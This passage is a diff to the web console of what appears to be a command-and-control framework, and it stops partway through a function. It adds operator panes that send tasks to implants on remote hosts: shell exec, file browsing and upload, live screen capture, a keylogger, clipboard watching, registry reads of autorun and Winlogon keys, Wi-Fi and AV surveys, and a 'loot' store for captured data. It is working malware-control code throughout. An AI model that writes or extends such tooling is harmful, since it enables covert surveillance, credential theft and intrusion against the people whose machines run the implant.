@@ -169,6 +169,10 @@
   dialog table { margin: 10px 0; }
   dialog td { white-space: normal; }
   pre.out { font: 11.5px var(--mono); white-space: pre-wrap; }
+  .toolsec { margin-top: 14px; border-top: 1px solid var(--line); padding-top: 8px; }
+  .tooltitle { margin: 0 0 6px; font-size: 12px; text-transform: uppercase; letter-spacing: .04em; color: var(--dim); }
+  .toolrow { display: flex; gap: 6px; align-items: center; flex-wrap: wrap; margin-bottom: 6px; }
+  .toolrow input, .toolrow select { min-width: 0; }
 </style>
 </head>
 <body>
@@ -200,6 +204,7 @@
           <button type="button" data-act="view-team">Team &amp; ATT&amp;CK wall</button>
           <button type="button" data-act="view-work">Workflows, queue &amp; alerts</button>
           <button type="button" data-act="view-rpc">RPC console</button>
+          <button type="button" data-act="view-loot">Loot &amp; artifacts</button>
           <hr>
           <button type="button" data-act="toggle-online">Online sessions only</button>
           <button type="button" data-act="toggle-density">Compact density</button>
@@ -555,6 +560,17 @@
     <div class="note">The rules are kept by the server; the ones in the configuration file are what it starts with.</div>
   </section>
 </div>
+  </div>
+  <div class="dockpane" id="pane-loot">
+<section class="wide">
+    <h2>loot &amp; artifacts</h2>
+    <div class="note">What the server's artifact store holds: files pulled from hosts, dumps, screenshots. Hash-verified in the store, downloaded whole, removed when the engagement ends, and pushed back to a host when a tool needs its bytes there.</div>
+    <button type="button" id="lootRefresh">refresh</button>
+    <input id="lootFilter" placeholder="filter names&hellip;">
+    <span id="lootState" class="dim"></span>
+    <div id="lootTable"></div>
+    <div id="lootPrev"></div>
+  </section>
   </div>
   <div class="dockpane" id="pane-rpc">
 <section class="wide">
@@ -1494,6 +1510,13 @@
   }
 
   function appendFeed(ev) {
+    // A session's id rides the meta of its first output chunk; hand it
+    // to whichever session pane is waiting for it (one watch at a time).
+    if (ev.kind === "task.output" && ev.data && ev.data.meta && ev.data.meta.session &&
+        sessionWatch && sessionWatch.tid === ev.task_id && !sessionWatch.sid) {
+      sessionWatch.sid = String(ev.data.meta.session);
+      if (sessionWatch.onSid) { sessionWatch.onSid(sessionWatch.sid); }
+    }
     var line = el("div");
     line.appendChild(el("span", stamp(ev.at), "t"));
     line.appendChild(document.createTextNode(" "));
@@ -1974,6 +1997,1067 @@
     queueBeacon(a, kind, argsFor(kind, rest));
   }
 
+  // ---- session tools and loot, the console's panes on this page ----------
+  //
+  // Everything below queues through the same /api/task submit the beacon
+  // console uses and reads back through the operator RPC task.get (via
+  // /api/rpc), so role checks and the audit line stay the server's.
+  // Task output arrives base64 (a []byte in JSON); text is decoded as
+  // UTF-8 for display, and an answer the page cannot parse is still
+  // shown as the implant wrote it, never guessed at.  Bytes meant for
+  // the server travel as {"base64": "...", "bytes": n}; the dashboard
+  // turns that shape back into bytes before dispatch (jsonArgs), which
+  // is what artifact.put and the upload/session tasks read.
+
+  function rpc(cmd, args) {
+    return fetch("/api/rpc", {
+      method: "POST",
+      headers: { "Content-Type": "application/json", "Authorization": "Bearer " + token },
+      body: JSON.stringify({ cmd: cmd, args: args || {} })
+    }).then(function (res) {
+      return res.text().then(function (text) {
+        if (!res.ok) { throw new Error(text || (res.status + " " + res.statusText)); }
+        return JSON.parse(text).data;
+      });
+    });
+  }
+
+  function taskSubmit(a, kind, args) {
+    return api("/api/task", {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({ id: a.id, kind: kind, args: args || {} })
+    }).then(function (res) { return res.task_id; });
+  }
+
+  function waitMs(ms) {
+    return new Promise(function (res) { setTimeout(res, ms); });
+  }
+
+  function b64decode(text) {
+    if (!text) { return null; }
+    try {
+      var bin = atob(String(text).replace(/\s+/g, ""));
+      var bytes = new Uint8Array(bin.length);
+      for (var i = 0; i < bin.length; i++) { bytes[i] = bin.charCodeAt(i); }
+      return bytes;
+    } catch (e) { return null; }
+  }
+
+  function b64encode(bytes) {
+    var s = "", CH = 0x8000;
+    for (var i = 0; i < bytes.length; i += CH) {
+      s += String.fromCharCode.apply(null, bytes.subarray(i, i + CH));
+    }
+    return btoa(s);
+  }
+
+  function encText(s) {
+    if (typeof TextEncoder !== "undefined") { return new TextEncoder().encode(s); }
+    var bin = unescape(encodeURIComponent(s));
+    var bytes = new Uint8Array(bin.length);
+    for (var i = 0; i < bin.length; i++) { bytes[i] = bin.charCodeAt(i); }
+    return bytes;
+  }
+
+  function decText(bytes) {
+    if (!bytes) { return ""; }
+    try { return new TextDecoder("utf-8").decode(bytes); } catch (e) { /* fall through */ }
+    var s = "";
+    for (var i = 0; i < bytes.length; i++) { s += String.fromCharCode(bytes[i]); }
+    return s;
+  }
+
+  function outBytes(task) {
+    if (!task || task.out === undefined || task.out === null || task.out === "") { return null; }
+    if (typeof task.out === "string") { return b64decode(task.out); }
+    if (typeof task.out === "object" && task.out.base64) { return b64decode(task.out.base64); }
+    return null;
+  }
+
+  function taskResult(task) {
+    var bytes = outBytes(task);
+    return {
+      tid: task.id, state: String(task.state || "").toLowerCase(), code: task.code,
+      err: task.err || "", bytes: bytes, text: decText(bytes)
+    };
+  }
+
+  function taskGet(tid) {
+    return rpc("task.get", { task_id: tid }).then(taskResult);
+  }
+
+  // runTask queues one task and polls it to a terminal state.  A task
+  // that fails still resolves (state/err say so); a task outliving the
+  // poll budget rejects honestly, and its answer lands in the Tasks pane.
+  function runTask(a, kind, args) {
+    return taskSubmit(a, kind, args).then(function (tid) {
+      var tries = 0;
+      function poll() {
+        return taskGet(tid).then(function (r) {
+          if (r.state === "done" || r.state === "failed" || r.state === "dead" || r.state === "error") { return r; }
+          tries++;
+          if (tries > 60) {
+            throw new Error("task " + tid + " is still " + (r.state || "running") +
+              "; the answer lands in the Tasks pane");
+          }
+          return waitMs(1500).then(poll);
+        });
+      }
+      return poll();
+    });
+  }
+
+  function clearNode(node) {
+    while (node.firstChild) { node.removeChild(node.firstChild); }
+  }
+
+  var humanSize = function (n) {
+    n = Number(n) || 0;
+    if (n < 1024) { return n + " B"; }
+    if (n < 1048576) { return (n / 1024).toFixed(1) + " KiB"; }
+    return (n / 1048576).toFixed(1) + " MiB";
+  };
+
+  function baseName(p) {
+    var parts = String(p).split(/[\\\/]/).filter(function (x) { return x.length; });
+    return parts.length ? parts[parts.length - 1] : p;
+  }
+
+  function stampForName(prefix, agentId, ext) {
+    var stamp = new Date().toISOString().replace(/[:.]/g, "-").slice(0, 19);
+    return prefix + "-" + String(agentId).slice(0, 8) + "-" + stamp + "." + ext;
+  }
+
+  function frameExt(bytes) {
+    if (!bytes || !bytes.length) { return "bin"; }
+    if (bytes[0] === 0x42 && bytes[1] === 0x4d) { return "bmp"; }
+    if (bytes[0] === 0x89 && bytes[1] === 0x50) { return "png"; }
+    if (bytes[0] === 0xff && bytes[1] === 0xd8) { return "jpg"; }
+    if (bytes[0] === 0x47 && bytes[1] === 0x49) { return "gif"; }
+    return "bin";
+  }
+
+  // The screenshot task hands back raw BMP (24bpp, BI_RGB); browsers will
+  // not reliably paint BMP, so the frame is decoded here to pixels and
+  // re-encoded as PNG data for the <img>.
+  function bmpPixels(bytes) {
+    if (!bytes || bytes.length < 54 || bytes[0] !== 0x42 || bytes[1] !== 0x4d) { return null; }
+    var dv = new DataView(bytes.buffer, bytes.byteOffset, bytes.byteLength);
+    var off = dv.getUint32(10, true);
+    var w = dv.getInt32(18, true), hRaw = dv.getInt32(22, true);
+    var bpp = dv.getUint16(28, true), comp = dv.getUint32(30, true);
+    if (comp !== 0 || (bpp !== 24 && bpp !== 32) || w <= 0 || hRaw === 0) { return null; }
+    var h = Math.abs(hRaw);
+    if (w > 8192 || h > 8192) { return null; }
+    var topDown = hRaw < 0;
+    var rowSize = Math.floor((bpp * w + 31) / 32) * 4;
+    if (off + rowSize * h > bytes.length) { return null; }
+    var out = new Uint8ClampedArray(w * h * 4);
+    var bb = bpp / 8;
+    for (var y = 0; y < h; y++) {
+      var p = off + (topDown ? y : (h - 1 - y)) * rowSize;
+      for (var x = 0; x < w; x++) {
+        var di = (y * w + x) * 4;
+        out[di] = bytes[p + 2]; out[di + 1] = bytes[p + 1]; out[di + 2] = bytes[p];
+        out[di + 3] = bpp === 32 ? bytes[p + 3] : 255;
+        p += bb;
+      }
+    }
+    return { w: w, h: h, data: out };
+  }
+
+  function bmpToPngUrl(bytes) {
+    var px = bmpPixels(bytes);
+    if (!px) { return null; }
+    try {
+      var cv = document.createElement("canvas");
+      cv.width = px.w; cv.height = px.h;
+      var ctx = cv.getContext("2d");
+      if (!ctx) { return null; }
+      var img = ctx.createImageData(px.w, px.h);
+      img.data.set(px.data);
+      ctx.putImageData(img, 0, 0);
+      return cv.toDataURL("image/png");
+    } catch (e) { return null; }
+  }
+
+  function imageUrl(bytes) {
+    if (!bytes || !bytes.length) { return null; }
+    if (bytes[0] === 0x42 && bytes[1] === 0x4d) { return bmpToPngUrl(bytes); }
+    if (bytes[0] === 0x89 && bytes[1] === 0x50) { return "data:image/png;base64," + b64encode(bytes); }
+    if (bytes[0] === 0xff && bytes[1] === 0xd8) { return "data:image/jpeg;base64," + b64encode(bytes); }
+    if (bytes[0] === 0x47 && bytes[1] === 0x49) { return "data:image/gif;base64," + b64encode(bytes); }
+    return null;
+  }
+
+  // saveToLoot stores bytes whole.  One put per chunk: the RPC request
+  // body is capped, so a frame bigger than one chunk travels as offset
+  // appends and the last chunk closes it (the server's put contract).
+  function saveToLoot(name, bytes) {
+    var CHUNK = 96 * 1024;
+    function put(off) {
+      var end = Math.min(bytes.length, off + CHUNK);
+      var last = end >= bytes.length;
+      return rpc("artifact.put", {
+        name: name, offset: off, eof: last,
+        data: { base64: b64encode(bytes.subarray(off, end)), bytes: end - off }
+      }).then(function () { return last ? null : put(end); });
+    }
+    return put(0);
+  }
+
+  function saveTextToLoot(agentId, kindLabel, text, statusEl) {
+    if (!text || !String(text).trim()) {
+      statusEl.textContent = "nothing captured yet — save after a capture";
+      return;
+    }
+    var bytes = encText(String(text));
+    var name = stampForName(kindLabel, agentId, "txt");
+    statusEl.textContent = "saving capture to loot as " + name + "…";
+    saveToLoot(name, bytes).then(function () {
+      statusEl.textContent = "saved capture to loot as " + name + " (" + humanSize(bytes.length) + ")";
+    }).catch(function (err) { statusEl.textContent = "save failed: " + err.message; });
+  }
+
+  function toolSection(title) {
+    var s = el("div", null, "toolsec");
+    s.appendChild(el("h4", title, "tooltitle"));
+    return s;
+  }
+
+  function toolRow() { return el("div", null, "toolrow"); }
+
+  function toolStatus(text) { return el("span", text, "dim"); }
+
+  function toolInput(placeholder, value) {
+    var n = document.createElement("input");
+    n.setAttribute("placeholder", placeholder);
+    if (value !== undefined) { n.value = value; }
+    return n;
+  }
+
+  function toolPre() {
+    var p = el("pre", "", "out");
+    p.style.display = "none";
+    return p;
+  }
+
+  function parseStamped(rest) {
+    var sm = rest.match(/^(\d{4}-\d{2}-\d{2}(?:[ T]\d{2}:\d{2}(?::\d{2})?)?|\d{2}:\d{2}(?::\d{2})?|-)\s+(.*)$/);
+    if (sm) { return { stamp: sm[1], rest: sm[2] }; }
+    return { stamp: "—", rest: rest };
+  }
+
+  function parsePs(text) {
+    var rows = [];
+    String(text || "").split("\n").forEach(function (line) {
+      var m = line.match(/^\s*(\d+)\s+(\d+)\s+(\S+)\s+(.*)$/);
+      if (!m) { return; }
+      var st = parseStamped(m[4].trim());
+      rows.push([m[1], m[2], m[3], st.stamp, st.rest]);
+    });
+    return rows;
+  }
+
+  function parseLs(text) {
+    var rows = [];
+    String(text || "").split("\n").forEach(function (line) {
+      var m = line.match(/^([d\-])\s+(\S+)\s+(\d+)\s+(.*)$/);
+      if (!m) { return; }
+      var st = parseStamped(m[4].trim());
+      rows.push({ dir: m[1] === "d", size: Number(m[3]), modified: st.stamp, full: st.rest });
+    });
+    return rows;
+  }
+
+  function procsSection(a) {
+    var s = toolSection("processes");
+    var box = el("div");
+    var st = toolStatus("ps, drawn as a table when the lines parse; raw otherwise");
+    var btn = elb("button", "list processes", "", function () {
+      st.textContent = "asking…";
+      runTask(a, "ps", {}).then(function (r) {
+        clearNode(box);
+        var rows = parsePs(r.text);
+        if (rows.length) {
+          var t = el("table");
+          var head = el("tr");
+          ["pid", "ppid", "user", "started", "command"].forEach(function (h) { head.appendChild(el("th", h)); });
+          t.appendChild(head);
+          rows.forEach(function (row) {
+            var tr = el("tr");
+            row.forEach(function (v) { tr.appendChild(el("td", v)); });
+            t.appendChild(tr);
+          });
+          box.appendChild(t);
+          st.textContent = rows.length + " processes · task " + r.tid;
+        } else {
+          box.appendChild(el("pre", r.text || r.err || "(empty)", "out"));
+          st.textContent = "task " + r.tid;
+        }
+      }).catch(function (err) { st.textContent = "error: " + err.message; });
+    });
+    var row = toolRow();
+    row.appendChild(btn); row.appendChild(st);
+    s.appendChild(row); s.appendChild(box);
+    return s;
+  }
+
+  function filesSection(a) {
+    var s = toolSection("files");
+    var box = el("div");
+    var prev = el("div");
+    var st = toolStatus("ls, cat preview and find on the host");
+    var pathIn = toolInput("path", ".");
+    var findIn = toolInput("name to find");
+    var fileIn = document.createElement("input");
+    fileIn.type = "file";
+    var cur = { path: "." };
+    function showFile(p) {
+      st.textContent = "reading " + p + "…";
+      runTask(a, "cat", { path: p, limit: 262144 }).then(function (r) {
+        clearNode(prev);
+        var url = r.bytes ? imageUrl(r.bytes) : null;
+        if (url) {
+          var img = document.createElement("img");
+          img.src = url; img.alt = p; img.style.maxWidth = "100%";
+          prev.appendChild(img);
+        } else {
+          var pre = el("pre", r.text || r.err || "(empty)", "out");
+          pre.style.display = "block";
+          prev.appendChild(pre);
+        }
+        st.textContent = p + " · task " + r.tid;
+      }).catch(function (err) { st.textContent = "error: " + err.message; });
+    }
+    function list(path) {
+      cur.path = path; pathIn.value = path;
+      st.textContent = "listing " + path + "…";
+      runTask(a, "ls", { path: path }).then(function (r) {
+        clearNode(box);
+        var rows = parseLs(r.text);
+        if (!rows.length) {
+          box.appendChild(el("pre", r.text || r.err || "(empty)", "out"));
+          st.textContent = "task " + r.tid;
+          return;
+        }
+        var t = el("table");
+        var head = el("tr");
+        ["", "size", "modified", "path"].forEach(function (h) { head.appendChild(el("th", h)); });
+        t.appendChild(head);
+        rows.forEach(function (row) {
+          var tr = el("tr");
+          tr.appendChild(el("td", row.dir ? "dir" : "file"));
+          tr.appendChild(el("td", humanSize(row.size)));
+          tr.appendChild(el("td", row.modified));
+          var td = el("td");
+          td.appendChild(elb("button", row.full, "", function () {
+            if (row.dir) { list(row.full); } else { showFile(row.full); }
+          }));
+          tr.appendChild(td);
+          t.appendChild(tr);
+        });
+        box.appendChild(t);
+        st.textContent = path + " · task " + r.tid;
+      }).catch(function (err) { st.textContent = "error: " + err.message; });
+    }
+    function find() {
+      var name = findIn.value.trim();
+      st.textContent = "finding…";
+      runTask(a, "find", { path: cur.path, name: name, max: 200 }).then(function (r) {
+        clearNode(box);
+        var hits = String(r.text || "").split("\n").filter(function (l) { return l.trim(); });
+        if (!hits.length) {
+          box.appendChild(el("pre", r.text || r.err || "(no hits)", "out"));
+          st.textContent = "task " + r.tid;
+          return;
+        }
+        hits.forEach(function (h) {
+          var p = h.trim();
+          box.appendChild(elb("button", p, "", function () { showFile(p); }));
+          box.appendChild(el("br"));
+        });
+        st.textContent = hits.length + " hits · task " + r.tid;
+      }).catch(function (err) { st.textContent = "error: " + err.message; });
+    }
+    function upload() {
+      var f = fileIn.files && fileIn.files[0];
+      if (!f) { st.textContent = "choose a file first"; return; }
+      if (f.size > 40000) {
+        st.textContent = f.name + " is " + humanSize(f.size) +
+          " — over the one-shot cap (the submit body here is capped); larger uploads travel from the console";
+        return;
+      }
+      var reader = new FileReader();
+      reader.onload = function () {
+        var bytes = new Uint8Array(reader.result);
+        var dest = (String(cur.path).replace(/\/+$/, "") + "/" + f.name).replace(/^\.\//, "");
+        st.textContent = "uploading " + f.name + "…";
+        runTask(a, "upload", {
+          path: dest, offset: 0, eof: true,
+          data: { base64: b64encode(bytes), bytes: bytes.length }
+        }).then(function (r) {
+          st.textContent = "uploaded " + dest + " · task " + r.tid;
+          list(cur.path);
+        }).catch(function (err) { st.textContent = "upload failed: " + err.message; });
+      };
+      reader.readAsArrayBuffer(f);
+    }
+    var row = toolRow();
+    row.appendChild(elb("button", "list", "", function () { list(pathIn.value.trim() || "."); }));
+    row.appendChild(pathIn);
+    row.appendChild(elb("button", "find", "", find));
+    row.appendChild(findIn);
+    row.appendChild(st);
+    var upRow = toolRow();
+    upRow.appendChild(fileIn);
+    upRow.appendChild(elb("button", "upload", "", upload));
+    upRow.appendChild(el("span", "one-shot uploads cap at about 40 KiB on this page; the submit body is capped server-side", "dim"));
+    s.appendChild(row); s.appendChild(upRow); s.appendChild(box); s.appendChild(prev);
+    return s;
+  }
+
+  function shellSection(a) {
+    var s = toolSection("shell (one-shot)");
+    var out = el("pre", "", "out");
+    out.style.display = "none";
+    var st = toolStatus("exec, one command at a time; for a live shell use the session section below");
+    var cmdIn = toolInput("command");
+    function run() {
+      var cmd = cmdIn.value.trim();
+      if (!cmd) { return; }
+      out.style.display = "block";
+      out.textContent += "$ " + cmd + "\n";
+      cmdIn.value = "";
+      st.textContent = "running…";
+      runTask(a, "exec", { cmd: cmd }).then(function (r) {
+        out.textContent += (r.text || r.err || "(no output)") + "\n";
+        out.scrollTop = out.scrollHeight;
+        st.textContent = "task " + r.tid;
+      }).catch(function (err) {
+        out.textContent += "error: " + err.message + "\n";
+        st.textContent = "error";
+      });
+    }
+    cmdIn.addEventListener("keydown", function (ev) { if (ev && ev.key === "Enter") { run(); } });
+    var row = toolRow();
+    row.appendChild(cmdIn);
+    row.appendChild(elb("button", "run", "", run));
+    row.appendChild(st);
+    s.appendChild(row); s.appendChild(out);
+    return s;
+  }
+
+  function screenSection(a) {
+    var s = toolSection("screen");
+    var img = document.createElement("img");
+    img.style.maxWidth = "100%"; img.style.display = "block"; img.style.background = "#000";
+    img.alt = "beacon screen"; img.style.display = "none";
+    var st = toolStatus("idle — grab a frame or go live");
+    var nameIn = toolInput("loot name (blank = auto)");
+    var ivSel = document.createElement("select");
+    [["1000", "every 1s"], ["2000", "every 2s"], ["5000", "every 5s"]].forEach(function (o) {
+      var op = document.createElement("option");
+      op.value = o[0]; op.textContent = o[1];
+      ivSel.appendChild(op);
+    });
+    ivSel.value = "2000";
+    var state = { live: false, frames: 0, fails: 0, timer: null, lastBytes: null };
+    var liveBtn = null;
+    function stopLive(why) {
+      state.live = false;
+      if (state.timer) { clearTimeout(state.timer); state.timer = null; }
+      if (liveBtn) { liveBtn.textContent = "▶ live"; }
+      st.textContent = (why || "stopped") + " · " + state.frames + " frames";
+    }
+    function grab() {
+      return runTask(a, "screenshot", {}).then(function (r) {
+        if (!r.bytes || !r.bytes.length) { throw new Error(r.text || r.err || "empty frame"); }
+        var url = imageUrl(r.bytes);
+        if (!url) {
+          throw new Error("frame is " + humanSize(r.bytes.length) +
+            " but not PNG/JPEG/GIF or BMP 24/32");
+        }
+        img.src = url; img.style.display = "block";
+        state.lastBytes = r.bytes;
+        state.frames++; state.fails = 0;
+        st.textContent = "frame " + state.frames + " · " + humanSize(r.bytes.length) +
+          " · " + new Date().toLocaleTimeString() + " · task " + r.tid;
+        return true;
+      }).catch(function (err) {
+        state.fails++;
+        st.textContent = "error: " + err.message + (state.fails > 1 ? " (" + state.fails + " in a row)" : "");
+        return false;
+      });
+    }
+    function loop() {
+      if (!state.live) { return; }
+      grab().then(function (ok) {
+        if (!state.live) { return; }
+        if (!ok && state.fails >= 3) { stopLive("stopped after 3 failures"); return; }
+        state.timer = setTimeout(loop, Number(ivSel.value) || 2000);
+      });
+    }
+    liveBtn = elb("button", "▶ live", "", function () {
+      if (state.live) { stopLive("stopped"); return; }
+      state.live = true; state.fails = 0;
+      liveBtn.textContent = "■ stop";
+      st.textContent = "going live…";
+      loop();
+    });
+    function saveFrame() {
+      if (!state.lastBytes) { st.textContent = "grab a frame first — nothing to save yet"; return; }
+      var name = nameIn.value.trim() || stampForName("screen", a.id, frameExt(state.lastBytes));
+      st.textContent = "saving " + name + " (" + humanSize(state.lastBytes.length) + ")…";
+      saveToLoot(name, state.lastBytes).then(function () {
+        st.textContent = "saved to loot as " + name + " · " + humanSize(state.lastBytes.length);
+      }).catch(function (err) { st.textContent = "save failed: " + err.message; });
+    }
+    function downloadFrame() {
+      if (!state.lastBytes) { st.textContent = "grab a frame first — nothing to download yet"; return; }
+      var name = stampForName("screen", a.id, frameExt(state.lastBytes));
+      var url = URL.createObjectURL(new Blob([state.lastBytes]));
+      var link = document.createElement("a");
+      link.href = url; link.download = name;
+      document.body.appendChild(link); link.click(); link.remove();
+      setTimeout(function () { URL.revokeObjectURL(url); }, 4000);
+      st.textContent = "frame downloaded as " + name;
+    }
+    var row = toolRow();
+    row.appendChild(elb("button", "grab one frame", "", function () { grab(); }));
+    row.appendChild(liveBtn); row.appendChild(ivSel);
+    row.appendChild(nameIn);
+    row.appendChild(elb("button", "save frame to loot", "", saveFrame));
+    row.appendChild(elb("button", "download frame", "", downloadFrame));
+    row.appendChild(st);
+    s.appendChild(row);
+    s.appendChild(img);
+    s.appendChild(el("div", "One screenshot task per frame; the cadence is bounded by the beacon's sleep. BMP frames are decoded to PNG in the browser. Saved frames are the implant's own bytes, unmodified.", "dim"));
+    return s;
+  }
+
+  function registrySection(a) {
+    var s = toolSection("registry reader");
+    var out = toolPre();
+    out.style.maxHeight = "300px"; out.style.overflow = "auto";
+    var st = toolStatus("Windows registry reads; a blank value describes the whole key");
+    var hive = document.createElement("select");
+    ["HKLM", "HKCU", "HKCR", "HKU"].forEach(function (h) {
+      var o = document.createElement("option");
+      o.value = h; o.textContent = h;
+      hive.appendChild(o);
+    });
+    var keyIn = toolInput("key path, e.g. SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run");
+    var valIn = toolInput("value name (blank = whole key)");
+    function read() {
+      var key = keyIn.value.trim();
+      out.style.display = "block";
+      if (!key) { out.textContent = "name a key first"; return; }
+      out.textContent = "reading…";
+      var args = { hive: hive.value, key: key };
+      var v = valIn.value.trim();
+      if (v) { args.value = v; }
+      runTask(a, "registry", args).then(function (r) {
+        out.textContent = hive.value + "\\" + key + (v ? " :: " + v : "") +
+          " · task " + r.tid + "\n" + (r.text || r.err || "(empty)");
+        st.textContent = "task " + r.tid;
+      }).catch(function (err) { out.textContent = "error: " + err.message; });
+    }
+    var row = toolRow();
+    row.appendChild(hive); row.appendChild(keyIn); row.appendChild(valIn);
+    row.appendChild(elb("button", "read", "", read));
+    var presets = toolRow();
+    [["HKLM", "SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run"],
+     ["HKCU", "SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run"],
+     ["HKLM", "SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon"],
+     ["HKLM", "SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Explorer"]].forEach(function (p) {
+      presets.appendChild(elb("button", p[0] + " · " + baseName(p[1]), "", function () {
+        hive.value = p[0]; keyIn.value = p[1]; read();
+      }));
+    });
+    s.appendChild(row); s.appendChild(presets); s.appendChild(st); s.appendChild(out);
+    return s;
+  }
+
+  function reconSection(a) {
+    var s = toolSection("recon");
+    var out = toolPre();
+    out.style.maxHeight = "340px"; out.style.overflow = "auto";
+    var st = toolStatus("one-shot reports; nothing runs until asked");
+    var triagePath = toolInput("triage path (blank = host default)");
+    var envFilter = toolInput("env filter (blank = all)");
+    function ask(kind, args, label) {
+      out.style.display = "block";
+      out.textContent = "asking " + label + "…";
+      runTask(a, kind, args || {}).then(function (r) {
+        out.textContent = label + " · task " + r.tid + "\n" + (r.text || r.err || "(empty)");
+        st.textContent = label + " " + (r.text ? "done" : "failed (" + r.state + ")");
+      }).catch(function (err) {
+        out.textContent = "error: " + err.message;
+        st.textContent = label + " failed";
+      });
+    }
+    var row1 = toolRow();
+    row1.appendChild(elb("button", "triage", "", function () {
+      var p = triagePath.value.trim(); ask("triage", p ? { path: p } : {}, "triage");
+    }));
+    row1.appendChild(triagePath);
+    row1.appendChild(elb("button", "windows", "", function () { ask("window.list", {}, "windows"); }));
+    row1.appendChild(elb("button", "netinfo", "", function () { ask("netinfo", {}, "netinfo"); }));
+    var row2 = toolRow();
+    row2.appendChild(elb("button", "env", "", function () {
+      var f = envFilter.value.trim(); ask("env", f ? { filter: f } : {}, "env");
+    }));
+    row2.appendChild(envFilter);
+    row2.appendChild(elb("button", "wifi", "", function () { ask("wifi.profiles", {}, "wifi profiles"); }));
+    row2.appendChild(elb("button", "usb", "", function () { ask("usb.history", {}, "usb history"); }));
+    row2.appendChild(elb("button", "av", "", function () { ask("av.survey", {}, "av survey"); }));
+    s.appendChild(row1); s.appendChild(row2); s.appendChild(st); s.appendChild(out);
+    return s;
+  }
+
+  function keylogSection(a) {
+    var s = toolSection("keylogger");
+    var out = toolPre();
+    out.style.maxHeight = "300px"; out.style.overflow = "auto";
+    var st = toolStatus("the beacon's own key logger; captures are bounded windows, not open-ended taps");
+    var secs = toolInput("seconds", "30");
+    var pathIn = toolInput("file path on host", "keylog.txt");
+    var state = { streaming: false, lastCapture: "" };
+    function record() {
+      var secsN = Math.max(1, Math.min(600, Number(secs.value) || 30));
+      var path = pathIn.value.trim() || "keylog.txt";
+      st.textContent = "starting recorder for " + secsN + "s → " + path + "…";
+      runTask(a, "keylog.file", { path: path, seconds: secsN }).then(function (r) {
+        if (r.state !== "done") { throw new Error(r.err || ("the recorder task " + r.state)); }
+        st.textContent = "recording… " + secsN + "s · task " + r.tid;
+        return waitMs(secsN * 1000).then(function () {
+          return runTask(a, "cat", { path: path, limit: 262144 });
+        }).then(function (c) {
+          out.style.display = "block";
+          state.lastCapture = c.text || "";
+          out.textContent = "keylog.file · " + path + "\n" + (c.text || c.err || "(nothing captured)");
+          st.textContent = "done — the file keeps appending across runs";
+        });
+      }).catch(function (err) { st.textContent = "error: " + err.message; });
+    }
+    function stream() {
+      if (state.streaming) { st.textContent = "already streaming; stop watching ends the watch"; return; }
+      var secsN = Math.max(5, Math.min(900, Number(secs.value) || 60));
+      state.streaming = true;
+      out.style.display = "block"; out.textContent = "";
+      st.textContent = "streaming " + secsN + "s — chunks append server-side as they arrive";
+      taskSubmit(a, "keylog", { seconds: secsN }).then(function (tid) {
+        var t0 = Date.now();
+        function poll() {
+          if (!state.streaming) { return; }
+          taskGet(tid).then(function (r) {
+            if (r.text) { out.textContent = r.text; state.lastCapture = r.text; }
+            if (r.state === "done" || r.state === "failed" || r.state === "dead" || r.state === "error") {
+              state.streaming = false;
+              st.textContent = "stream ended (" + r.state + ") · task " + tid;
+              return;
+            }
+            if (Date.now() - t0 > (secsN + 45) * 1000) {
+              state.streaming = false;
+              st.textContent = "watching stopped (the stream may still run on the host)";
+              return;
+            }
+            setTimeout(poll, 2000);
+          }).catch(function (err) {
+            state.streaming = false;
+            st.textContent = "error: " + err.message;
+          });
+        }
+        poll();
+      }).catch(function (err) {
+        state.streaming = false;
+        st.textContent = "error: " + err.message;
+      });
+    }
+    var row = toolRow();
+    row.appendChild(secs);
+    row.appendChild(elb("button", "record to file", "", record));
+    row.appendChild(elb("button", "stream live", "", stream));
+    row.appendChild(elb("button", "stop watching", "", function () {
+      state.streaming = false; st.textContent = "watching stopped";
+    }));
+    var row2 = toolRow();
+    row2.appendChild(pathIn);
+    row2.appendChild(elb("button", "save capture to loot", "", function () {
+      saveTextToLoot(a.id, "keylog", state.lastCapture, st);
+    }));
+    row2.appendChild(el("span", "file mode appends on the host; read back after the window", "dim"));
+    s.appendChild(row); s.appendChild(row2); s.appendChild(st); s.appendChild(out);
+    return s;
+  }
+
+  function clipboardSection(a) {
+    var s = toolSection("clipboard watch");
+    var log = el("div");
+    var st = toolStatus("watcher idle — start it, copy something on the host, then poll");
+    var iv = toolInput("interval ms", "1000");
+    var entries = [];
+    var state = { auto: false, timer: null };
+    function renderLog() {
+      clearNode(log);
+      if (!entries.length) {
+        log.appendChild(el("div", "nothing drained yet", "dim"));
+        return;
+      }
+      entries.forEach(function (e) {
+        var pre = el("pre", e, "out");
+        pre.style.display = "block";
+        pre.style.maxHeight = "160px"; pre.style.overflow = "auto"; pre.style.marginTop = "8px";
+        log.appendChild(pre);
+      });
+    }
+    function act(action) {
+      st.textContent = action + "…";
+      var args = { action: action };
+      if (action === "start") { args.interval_ms = Math.max(100, Number(iv.value) || 1000); }
+      return runTask(a, "clipboard.watch", args).then(function (r) {
+        var first = String(r.text || r.err || "").split("\n")[0];
+        st.textContent = (first || action) + " · task " + r.tid;
+        if (action === "poll") {
+          var body = String(r.text || "").split("\n").slice(1).join("\n").trim();
+          if (body) {
+            entries.push(new Date().toLocaleTimeString() + "\n" + body);
+            while (entries.length > 50) { entries.shift(); }
+            renderLog();
+          }
+        }
+      }).catch(function (err) { st.textContent = "error: " + err.message; });
+    }
+    function stopAuto() {
+      state.auto = false;
+      if (state.timer) { clearTimeout(state.timer); state.timer = null; }
+      autoBtn.textContent = "auto-poll";
+    }
+    var autoBtn = elb("button", "auto-poll", "", function () {
+      if (state.auto) { stopAuto(); st.textContent = "auto-poll off"; return; }
+      state.auto = true; autoBtn.textContent = "■ stop auto";
+      function loop() {
+        if (!state.auto) { return; }
+        act("poll").then(function () {
+          if (state.auto) { state.timer = setTimeout(loop, 3000); }
+        });
+      }
+      loop();
+    });
+    var row = toolRow();
+    row.appendChild(iv);
+    row.appendChild(elb("button", "start watcher", "", function () { act("start"); }));
+    row.appendChild(elb("button", "poll now", "", function () { act("poll"); }));
+    row.appendChild(autoBtn);
+    row.appendChild(elb("button", "stop watcher", "", function () { stopAuto(); act("stop"); }));
+    row.appendChild(elb("button", "status", "", function () { act("status"); }));
